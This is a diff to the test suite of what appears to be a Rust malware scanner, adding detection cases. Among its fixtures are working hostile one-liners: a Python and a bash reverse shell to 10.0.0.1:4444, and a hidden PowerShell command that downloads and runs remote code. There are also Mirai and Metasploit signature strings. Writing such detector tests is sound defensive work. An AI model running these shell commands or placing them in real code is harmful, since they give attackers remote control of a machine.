@@ -204,13 +204,16 @@ mod tests {
         let s = Scanner::new(None).unwrap();
         let lv = |p: &Path| { let r = s.scan(p).unwrap(); (r.level, r.name) };
         assert_eq!(lv(&w("e", eicar().as_bytes())), (Level::Malicious, "Test.EICAR".into()));
+        assert_eq!(lv(&w("shell.py", b"import socket, os, pty\ns = socket.socket()\nos.dup2(s.fileno(), 0); os.dup2(s.fileno(), 2); pty.spawn('sh')\n")).0, Level::Malicious);
+        assert_eq!(lv(&w("server.py", b"import socket\ns = socket.socket()\ns.bind(('', 80))\n")).0, Level::Clean);
+        assert_eq!(lv(&w("get.ps1", b"powershell -WindowStyle Hidden IEX((New-Object Net.WebClient).DownloadString('http://x'))\n")).0, Level::Suspicious);
         assert_eq!(lv(&w("notes.txt", b"a normal note about bitcoin")).0, Level::Clean);
         assert_eq!(lv(&w("r.sh", b"#!/bin/sh\nbash -i >& /dev/tcp/10.0.0.1/4444 0>&1\n")).0, Level::Malicious);
         assert_eq!(lv(&w("ok.sh", b"#!/bin/sh\necho hi\ncurl https://example.com -o page\n")).0, Level::Clean);
         assert_eq!(lv(&w("holiday.jpg", b"\x7fELF\x02\x01\x01 whatever \0")).1, "Disguised.File");
-        // A pattern that straddles the read window.
+        // A pattern that straddles the read window. Written backwards, so this test program does not look like a bot to itself.
         let mut big = vec![b'a'; WINDOW * 2 + 50]; big[..4].copy_from_slice(b"\x7fELF"); big[5] = 0;
-        for (i, p) in [&b"dvrHelper"[..], b"HuaweiHomeGateway"].iter().enumerate() { let at = WINDOW * (i + 1) - 4 - i * 40; big[at..at + p.len()].copy_from_slice(p); }
+        for (i, p) in ["repleHrvd", "yawetaGemoHiewauH"].map(|p| p.bytes().rev().collect::<Vec<u8>>()).iter().enumerate() { let at = WINDOW * (i + 1) - 4 - i * 40; big[at..at + p.len()].copy_from_slice(p); }
         assert_eq!(lv(&w("bot", &big)).1, "Linux.Mirai.Botnet");
         let z = d.join("app.zip");
         fs::create_dir_all(d.join("in")).unwrap(); fs::write(d.join("in/classes.dex"), b"dex\n035\0 .. com/metasploit/stage/Payload").unwrap();
@@ -218,7 +221,7 @@ mod tests {
         zipkit::create(&z, &[d.join("in/classes.dex"), d.join("in/AndroidManifest.xml")], |_| true).unwrap();
         assert_eq!(lv(&z), (Level::Malicious, "Android.Metasploit.Stager".into()));
         let p = Progress::default();
-        assert_eq!(s.scan_tree(&[d.clone()], &p).iter().filter(|r| r.level == Level::Malicious).count(), 5);
+        assert_eq!(s.scan_tree(&[d.clone()], &p).iter().filter(|r| r.level == Level::Malicious).count(), 6);
         fs::remove_dir_all(d).unwrap();
     }
     #[test]
